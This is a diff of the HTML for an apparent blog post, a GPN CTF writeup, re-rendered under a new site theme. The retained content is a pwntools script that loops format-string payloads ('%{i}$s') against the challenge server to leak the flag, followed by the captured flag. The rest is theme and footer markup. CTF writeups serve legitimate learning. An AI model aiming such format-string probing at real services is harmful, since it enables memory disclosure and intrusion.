-<span class="giallo-l"><span>context</span><span style="color: #89DDFF;">.</span><span>log_level</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">error</span><span style="color: #89DDFF;">&#39;</span></span>
+<span class="giallo-l"><span>context</span><span class="z-15">.</span><span>log_level</span><span class="z-15"> = &#39;</span><span class="z-20">error</span><span class="z-15">&#39;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">def</span><span style="color: #7AA2F7;"> bruteforce</span><span style="color: #9ABDF5;">():</span></span>
-<span class="giallo-l"><span>    i</span><span style="color: #89DDFF;"> =</span><span style="color: #FF9E64;"> 0</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    for</span><span> i</span><span style="color: #BB9AF7;"> in</span><span style="color: #0DB9D7;"> range</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">0</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 9999</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span>        p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ECE6A;">mountdale-of-epic-riches.gpn23.ctf.kitctf.de</span><span style="color: #89DDFF;">&quot;, &quot;</span><span style="color: #9ECE6A;">443</span><span style="color: #89DDFF;">&quot;,</span><span style="color: #E0AF68;"> ssl</span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;">True</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">        print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;trying </span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">i</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">        #p = remote(&#39;localhost&#39;, 1337)</span></span>
-<span class="giallo-l"><span>        p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span><span style="color: #51597D;font-style: italic;"> # give me a file to read</span></span>
-<span class="giallo-l"><span>        payload</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> f</span><span style="color: #9ECE6A;">&#39;%</span><span style="color: #BB9AF7;">{</span><span style="color: #C0CAF5;">i</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">$s&#39;</span></span>
-<span class="giallo-l"><span>        p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">send</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>        candidate</span><span style="color: #89DDFF;"> =</span><span> p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvall</span><span style="color: #9ABDF5;">()</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">decode</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">latin-1</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">        if</span><span style="color: #89DDFF;"> &#39;</span><span style="color: #9ECE6A;">GPN</span><span style="color: #89DDFF;">&#39;</span><span style="color: #BB9AF7;"> in</span><span> candidate</span><span style="color: #89DDFF;">:</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">            print</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">candidate</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">            break</span></span>
+<span class="giallo-l"><span class="z-24">def</span><span class="z-13"> bruteforce</span><span class="z-18">():</span></span>
+<span class="giallo-l"><span>    i</span><span class="z-15"> =</span><span class="z-33"> 0</span></span>
+<span class="giallo-l"><span class="z-24">    for</span><span> i</span><span class="z-24"> in</span><span class="z-1"> range</span><span class="z-18">(</span><span class="z-33">0</span><span class="z-15">,</span><span class="z-33"> 9999</span><span class="z-18">)</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span>        p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-20">mountdale-of-epic-riches.gpn23.ctf.kitctf.de</span><span class="z-15">&quot;, &quot;</span><span class="z-20">443</span><span class="z-15">&quot;,</span><span class="z-29"> ssl</span><span class="z-15">=</span><span class="z-33">True</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">        print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;trying </span><span class="z-24">{</span><span class="z-25">i</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">        #p = remote(&#39;localhost&#39;, 1337)</span></span>
+<span class="giallo-l"><span>        p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span><span class="z-5 z-i"> # give me a file to read</span></span>
+<span class="giallo-l"><span>        payload</span><span class="z-15"> =</span><span class="z-24"> f</span><span class="z-20">&#39;%</span><span class="z-24">{</span><span class="z-25">i</span><span class="z-24">}</span><span class="z-20">$s&#39;</span></span>
+<span class="giallo-l"><span>        p</span><span class="z-15">.</span><span class="z-13">send</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>        candidate</span><span class="z-15"> =</span><span> p</span><span class="z-15">.</span><span class="z-13">recvall</span><span class="z-18">()</span><span class="z-15">.</span><span class="z-13">decode</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">latin-1</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-24">        if</span><span class="z-15"> &#39;</span><span class="z-20">GPN</span><span class="z-15">&#39;</span><span class="z-24"> in</span><span> candidate</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-1">            print</span><span class="z-18">(</span><span class="z-25">candidate</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-24">            break</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">bruteforce</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span class="z-13">bruteforce</span><span class="z-18">()</span></span></code></pre>
 <p><code>GPNCTF{up_and_D0wN_A11_ARound_60es_TH3_N_dIM3n5I0NA1_Circ13_WTf_Is_THis_flA6}</code></p>
 
+        </section>
+        
+        
+
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+        </article>
+</main>
+
+<span id="copy-success" class="hidden">
+        コピーしました！
+    </span>
+    <span id="copy-init" class="hidden">
+        コードをクリップボードにコピー
+    </span>
+    <script defer src="https://figaro-san.github.io/js/copyCodeToClipboard.min.js"></script>
+    </div>
+    <footer>
+    <section>
+        <nav class="socials nav-navs">
+        </nav>
+
+        
+        <nav class="nav-navs">
+        </nav>
+
+        <div class="credits">
+            
+
+            <small>
+                
+                Powered by
+                <a rel=""  href="https://www.getzola.org">Zola</a>
+                と
+                <a rel=""  href="https://github.com/welpo/tabi">tabi</a>
+
+                </small>
         </div>
+    </section>
 
-        
-            <div class="pagination">
-                <div class="pagination__title">
-                    <span class="pagination__title-h">Thanks for reading! Read other posts?</span>
-                    <hr />
-                </div>
-                <div class="pagination__buttons">
-                        <span class="button previous">
-                            <a href="https://figaro-san.github.io/damctf-2025/">
-                                <span class="button__icon">←</span>&nbsp;
-                                <span class="button__text">DamCTF 2025 Writeup</span>
-                            </a>
-                        </span>
-                    
-                    
-                        <span class="button next">
-                            <a href="https://figaro-san.github.io/seccon-beginners-ctf-2025/">
-                                <span class="button__text">SECCON Beginners CTF 2025 writeup</span>&nbsp;
-                                <span class="button__icon">→</span>
-                            </a>
-                        </span>
-                    </div>
-            </div>
-        
-    </div>
-
-    </div>
-
-    
-    <footer class="footer">
-        <div class="footer__inner">
-                <div class="copyright">
-                        <span>© 
-    2026
- Powered by <a href="https://www.getzola.org/">Zola</a></span>
-                    <span class="copyright-theme">
-                        <span class="copyright-theme-sep">:: </span>
-                        Theme: <a href="https://github.com/pawroman/zola-theme-terminimal/">Terminimal</a> by pawroman
-                    </span>
-                </div>
-            </div>
     </footer>
-    
 
-</div>
+
+    
+    
 </body>
 
 </html>
